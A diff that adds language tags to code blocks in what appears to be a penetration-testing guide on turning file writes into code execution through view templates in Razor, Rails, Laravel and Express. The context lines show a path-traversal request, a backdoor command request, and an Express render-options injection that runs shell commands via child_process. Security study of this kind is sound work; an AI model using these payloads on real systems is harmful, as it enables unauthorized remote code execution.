@@ -28,7 +28,7 @@ server static-file protections** — framework reads via internal `File.Exists()
 Controller `return View()` without explicit path → Razor searches predictable
 locations via internal `File.Exists()` (bypasses IIS request filtering):
 
-```
+```text
 ~/Views/{Controller}/{Action}.cshtml
 ~/Views/Shared/{Action}.cshtml
 ~/Areas/{Area}/Views/{Controller}/{Action}.cshtml
@@ -84,7 +84,7 @@ Two auto-resolution mechanisms:
 **Wildcard** (`get '/pages/*action', controller: 'pages'`): write `.erb`
 anywhere reachable, use traversal in URL:
 
-```
+```http
 GET /pages/../../../../tmp/uploads/evil.html
 ```
 
@@ -110,7 +110,7 @@ end
 
 Detection — identifying wildcard routes (black box):
 
-```
+```bash
 curl -i https://target.example.com/pages/nonexistent_action_xyz
 # Wildcard: "Missing template pages/nonexistent_action_xyz"
 # Non-wildcard: 404 or "No route matches"
@@ -181,7 +181,7 @@ Blade (`.blade.php`) compiled to PHP and executed.
 
 If `Route::get('/page/{name}', fn($name) => view($name))`:
 
-```
+```http
 GET /page/backdoor?cmd=whoami
 ```
 
@@ -231,7 +231,7 @@ Express resolves `res.render('name', data)` to template files in configured
 
 If app passes `req.query`/`req.body` directly as second arg to `res.render()`:
 
-```
+```http
 GET /profile?settings[view options][outputFunctionName]=x;process.mainModule.require('child_process').execSync('whoami');//
 ```
 
@@ -263,7 +263,7 @@ immediately.
 
 ## Exploitation Decision Tree
 
-```
+```text
 [Have write-path traversal]
     |
     +-- Identify framework (headers, cookies, error pages)
